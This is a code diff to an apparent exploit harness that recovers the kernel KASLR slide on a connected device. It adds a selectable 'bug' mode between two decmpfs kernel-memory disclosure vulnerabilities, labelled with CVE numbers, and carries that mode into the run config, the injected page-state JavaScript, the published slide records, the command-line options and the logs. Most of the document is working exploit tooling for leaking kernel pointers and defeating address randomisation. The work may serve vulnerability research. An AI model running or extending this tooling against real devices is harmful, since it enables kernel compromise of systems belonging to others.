@@ -101,6 +101,33 @@ def _env_bool(name, default):
     return str(v).strip().lower() in ("1", "true", "yes", "on")
 
 
+def _env_str(name, default):
+    v = os.environ.get(name)
+    if v is None or str(v).strip() == "":
+        return str(default)
+    return str(v).strip()
+
+
+def _norm_xattr_mode(v):
+    s = str(v or "").strip().lower().replace("-", "").replace("_", "")
+    if s in ("lzfse", "lzbitmap"):
+        return s
+    return None
+
+
+XATTR_META = {
+    "lzfse": {"name": "LZFSE", "cve": "CVE-2026-132470",
+              "plain": 698, "xattr_bytes": 58},
+    "lzbitmap": {"name": "LZBITMAP", "cve": "CVE-2026-113910",
+                 "plain": 0, "xattr_bytes": 370},
+}
+XATTR_MODE = _norm_xattr_mode(_env_str("OVERNIGHT_BUG", "lzfse")) or "lzfse"
+
+
+def xattr_meta(mode=None):
+    return XATTR_META.get(mode or XATTR_MODE, XATTR_META["lzfse"])
+
+
 MAX_CYCLES = _env_int("OVERNIGHT_MAX_CYCLES", 0)
 REPLICATES_PER_BOOT = _env_int(
     "OVERNIGHT_REPLICATES_PER_BOOT",
@@ -760,6 +787,7 @@ STATE_EXPR = r'''(()=>{try{
   try { if (t.hits && t.hits.length) hs=t.hits[t.hits.length-1].s; } catch(e0) {}
   return JSON.stringify({
     running:t.running, done:t.done, stop:t.stop, phase:t.phase,
+    xattrMode:t.xattrMode, xattrBytes:(window.sys&&window.sys.kaslr&&window.sys.kaslr.MODES&&window.sys.kaslr.MODES[t.xattrMode]?window.sys.kaslr.MODES[t.xattrMode].xattrBytes:null),
     samples:t.samples, ok:t.ok, fail:t.fail, foreign:t.foreign,
     kptrMax:t.kptrMax, cleanMax:t.cleanKptrMax,
     chainPages:t.chainPages, chainBest:t.chainBest,
@@ -794,6 +822,7 @@ def _parse_last_json(out):
 def fresh_run(S):
     cfg = {
         "maxSamples": MAX_SAMPLES, "paceMs": PACE_MS,
+        "xattrMode": XATTR_MODE,
         "pressureCalls": 18, "pressureBufMB": 8, "callsPerPressureFile": 2,
         "workers": 120, "workerIdleMs": 1500, "waitAfterChurnMs": 6000,
         "fastFresh": True, "keepPressure": False, "stopOnChain": True,
@@ -1013,7 +1042,8 @@ def publish_slide(slide_hex, votes, runner_votes, runner_slide_hex, boot, word_c
     runner = int(runner_slide_hex, 16) if runner_slide_hex else None
     rec = {"slide": slide, "votes": votes, "runnerUpVotes": runner_votes,
            "runnerUpSlide": runner, "boot": boot, "wordCount": word_count,
-           "chainCount": chain_count}
+           "chainCount": chain_count, "xattrMode": XATTR_MODE,
+           "cve": xattr_meta()["cve"]}
     expr = r'''(()=>{try{
       var rec = %s;
       var f=document.getElementById("nc8x-hb-frame");
@@ -1287,6 +1317,12 @@ def build_parser():
     p.add_argument("--force-fetch", action="store_true",
                    help="re-download the pinned kernelcache into the cache "
                         "even if a valid cached copy exists")
+    p.add_argument("--bug", "--decmpfs-mode", dest="bug",
+                   type=lambda s: str(s).strip().lower(),
+                   choices=("lzfse", "lzbitmap"), default=XATTR_MODE,
+                   help="decmpfs kernel-memory disclosure to use: lzfse "
+                        "(CVE-2026-132470, default) or lzbitmap "
+                        "(CVE-2026-113910)")
     p.add_argument("--plan", "--dry-run", dest="plan", action="store_true",
                    help="print planned actions and config; no device calls")
     p.add_argument("--udid", default=None,
@@ -1297,9 +1333,15 @@ def build_parser():
 def apply_config(args):
     global MAX_CYCLES, REPLICATES_PER_BOOT, MAX_PAGES, MAX_SAMPLES, PACE_MS
     global PREFLIGHT, RECOVER_TIMEOUT, MAX_BAD_BOOTS, HOLD_ATTEMPTS
-    global MAX_HOLD_ATTEMPTS, CLEANUP, EXPECTED_KC_UUID, UDID
+    global MAX_HOLD_ATTEMPTS, CLEANUP, EXPECTED_KC_UUID, UDID, XATTR_MODE
     if getattr(args, "udid", None):
         UDID = str(args.udid).strip()
+    bug = getattr(args, "bug", None)
+    if bug is not None:
+        nm = _norm_xattr_mode(bug)
+        if not nm:
+            raise ValueError("bad --bug value %r (use lzfse or lzbitmap)" % (bug,))
+        XATTR_MODE = nm
     MAX_CYCLES = max(0, int(args.max_cycles))
     REPLICATES_PER_BOOT = max(1, int(args.replicates_per_boot))
     MAX_PAGES = REPLICATES_PER_BOOT
@@ -1324,6 +1366,9 @@ def print_plan(overnight=False, hold=True):
           % (PREFLIGHT, RECOVER_TIMEOUT, MAX_BAD_BOOTS, HOLD_ATTEMPTS))
     print("  cleanup=%s expected_kc_uuid=%s"
           % (CLEANUP, EXPECTED_KC_UUID))
+    xm = xattr_meta()
+    print("  xattr_mode=%s (%s) plain=%s xattr_bytes=%s"
+          % (XATTR_MODE, xm["cve"], xm["plain"], xm["xattr_bytes"]))
     print("  kernelcache=%s" % KC)
     print("  out=%s data=%s" % (OUT, DATA_DIR))
     if overnight:
@@ -1505,8 +1550,13 @@ def run_replicates(cycle, rec, base, boot, pinfo, S_expected):
                            "abort", "elapsedMs", "error", "holdCheck", "bfree",
                            "snaps", "hitSample", "workers", "spawnFail",
                            "pressureCalls", "pressureBytes", "fastDraws",
-                           "fastCalibrations", "fastFallbacks", "cleanSamples")
+                           "fastCalibrations", "fastFallbacks", "cleanSamples",
+                           "xattrMode", "xattrBytes")
                           if k in fresh}
+        p_rec["xattr_mode"] = XATTR_MODE
+        p_rec["xattr_cve"] = xattr_meta()["cve"]
+        rec["xattr_mode"] = XATTR_MODE
+        rec["xattr_cve"] = xattr_meta()["cve"]
         chain_details = fresh.get("chainDetails") or []
         chain_found = bool(chain_details) or (fresh.get("chainPages", 0) > 0) or (fresh.get("chainBest", 0) >= 3)
         hit_sample = fresh.get("hitSample")
@@ -1785,11 +1835,12 @@ def main(argv=None):
         kc_info.get("sha256"), kc_info.get("uuid")))
 
     if getattr(args, "overnight", False):
-        log("overnight KASLR loop starting pid=%s max_cycles=%s "
-            "replicates_per_boot=%s max_samples=%s pace_ms=%s preflight=%s "
-            "cleanup=%s" % (
-                os.getpid(), MAX_CYCLES, REPLICATES_PER_BOOT, MAX_SAMPLES,
-                PACE_MS, PREFLIGHT, CLEANUP))
+        xm = xattr_meta()
+        log("overnight KASLR loop starting pid=%s xattr_mode=%s (%s) "
+            "max_cycles=%s replicates_per_boot=%s max_samples=%s pace_ms=%s "
+            "preflight=%s cleanup=%s" % (
+                os.getpid(), XATTR_MODE, xm["cve"], MAX_CYCLES,
+                REPLICATES_PER_BOOT, MAX_SAMPLES, PACE_MS, PREFLIGHT, CLEANUP))
         cycle = 0
         bad_boots = 0
         while True:
@@ -1800,6 +1851,7 @@ def main(argv=None):
             t_cycle = time.time()
             rec = {
                 "cycle": cycle, "started_at": now_iso(), "pages": [],
+                "xattr_mode": XATTR_MODE, "xattr_cve": xattr_meta()["cve"],
                 "hold_ok": False, "hold_attempts": 0, "slide": None,
                 "boot_session": "", "S": "",
             }
@@ -1839,9 +1891,12 @@ def main(argv=None):
     # after a slide is published.
     existing = read_records()
     cycle = max([int(r.get("cycle") or 0) for r in existing] or [0]) + 1
+    xm = xattr_meta()
     log("KASLR slide recovery starting pid=%s boot=current (no initial reboot) "
-        "replicates_per_boot=%s max_samples=%s pace_ms=%s cleanup=%s" % (
-            os.getpid(), REPLICATES_PER_BOOT, MAX_SAMPLES, PACE_MS, CLEANUP))
+        "xattr_mode=%s (%s) replicates_per_boot=%s max_samples=%s pace_ms=%s "
+        "cleanup=%s" % (
+            os.getpid(), XATTR_MODE, xm["cve"], REPLICATES_PER_BOOT,
+            MAX_SAMPLES, PACE_MS, CLEANUP))
     first_attempt = True
     attempts = 0
     failed_boots = 0
@@ -1853,6 +1908,7 @@ def main(argv=None):
         t_cycle = time.time()
         rec = {
             "cycle": cycle, "mode": "kaslr", "started_at": now_iso(),
+            "xattr_mode": XATTR_MODE, "xattr_cve": xattr_meta()["cve"],
             "pages": [], "hold_ok": False, "hold_attempts": 0,
             "slide": None, "boot_session": "", "S": "",
         }
